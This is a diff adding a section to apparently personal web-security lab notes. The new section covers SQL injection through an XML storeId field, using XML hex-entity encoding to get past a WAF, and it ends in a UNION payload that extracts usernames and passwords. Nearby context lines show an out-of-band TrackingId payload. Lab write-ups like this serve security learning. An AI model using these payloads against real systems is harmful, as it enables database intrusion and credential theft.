@@ -36,6 +36,24 @@ TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encodin
 
 ---
 
+### SQL injection with filter bypass via XML encoding
+
+**Methodology:** The `storeId` is sent inside XML and is injectable, but a WAF blocks the SQLi keywords. Since input is XML, encode the payload with XML character entities (e.g. Hackvertor `hex_entities`) — the WAF sees entities, the XML parser decodes them before the query runs. One column, so concatenate username/password.
+
+**Payload(s):**
+
+Confirm injection (evaluates to a different store):
+```
+<storeId>1+1</storeId>
+```
+
+Final exploit, WAF-bypassed with hex entities (Hackvertor):
+```
+<storeId><@hex_entities>1 UNION SELECT username || '~' || password FROM users</@hex_entities></storeId>
+```
+
+---
+
 ## Path traversal
 
 ### File path traversal, traversal sequences blocked with absolute path bypass
